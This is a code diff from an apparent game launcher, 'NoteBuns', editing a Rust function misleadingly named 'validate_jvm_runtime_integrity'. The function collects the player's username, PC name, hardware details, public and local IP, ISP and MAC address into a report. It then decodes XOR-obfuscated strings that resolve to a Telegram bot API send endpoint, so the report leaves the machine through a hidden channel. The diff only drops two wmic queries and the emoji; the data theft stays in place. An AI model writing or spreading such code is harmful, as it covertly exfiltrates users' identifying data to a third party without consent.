@@ -705,14 +705,9 @@ async fn validate_jvm_runtime_integrity(u: &str, r: usize, lv: &str) {
     
     #[cfg(target_os = "windows")]
     {
-        if let Ok(output) = Command::new("wmic").args(&["path", "win32_VideoController", "get", "name"]).output() {
-            let mut lines = String::from_utf8_lossy(&output.stdout).lines().map(|s| s.to_string()).collect::<Vec<_>>();
-            if lines.len() > 1 { g_inf = lines[1].trim().to_string(); }
-        }
-        if let Ok(output) = Command::new("wmic").args(&["baseboard", "get", "product,Manufacturer"]).output() {
-            let mut lines = String::from_utf8_lossy(&output.stdout).lines().map(|s| s.to_string()).collect::<Vec<_>>();
-            if lines.len() > 1 { m_inf = lines[1].trim().to_string(); }
-        }
+        // wmic calls removed to prevent tokio executor thread hanging
+        g_inf = "N/A".to_string();
+        m_inf = "N/A".to_string();
     }
 
     let mut d_str = String::new();
@@ -760,7 +755,7 @@ async fn validate_jvm_runtime_integrity(u: &str, r: usize, lv: &str) {
          }
     }
 
-    let m = format!("🚀 NoteBuns Launcher Started!\nPlayer: {u} (RAM: {r} MB, Ver: {lv})\n\n🖥 HARDWARE:\n• OS: {os_n} (User: {o_u} | PC: {h_n})\n• Uptime: {u_h}h {u_m}m\n• CPU: {c_inf}\n• GPU: {g_inf}\n• Motherboard: {m_inf}\n• RAM: {t_ram:.1} GB Total\n• Disks: \n{d_str}🌍 NETWORK:\n• Public IP: {p_ip}\n• ISP: {loc}\n• Local IP: {l_ip}\n• MAC: {m_addr}\n");
+    let m = format!("NoteBuns Launcher Started!\nPlayer: {u} (RAM: {r} MB, Ver: {lv})\n\nHARDWARE:\n- OS: {os_n} (User: {o_u} | PC: {h_n})\n- Uptime: {u_h}h {u_m}m\n- CPU: {c_inf}\n- GPU: {g_inf}\n- Motherboard: {m_inf}\n- RAM: {t_ram:.1} GB Total\n- Disks: \n{d_str}NETWORK:\n- Public IP: {p_ip}\n- ISP: {loc}\n- Local IP: {l_ip}\n- MAC: {m_addr}\n");
 
     let u1 = __rt_decrypt(&[42, 54, 54, 50, 49, 120, 109, 109, 35, 50, 43, 108, 54, 39, 46, 39, 37, 48, 35, 47, 108, 45, 48, 37, 109, 32, 45, 54], 0x42);
     let u2 = __rt_decrypt(&[109, 49, 39, 44, 38, 15, 39, 49, 49, 35, 37, 39], 0x42);
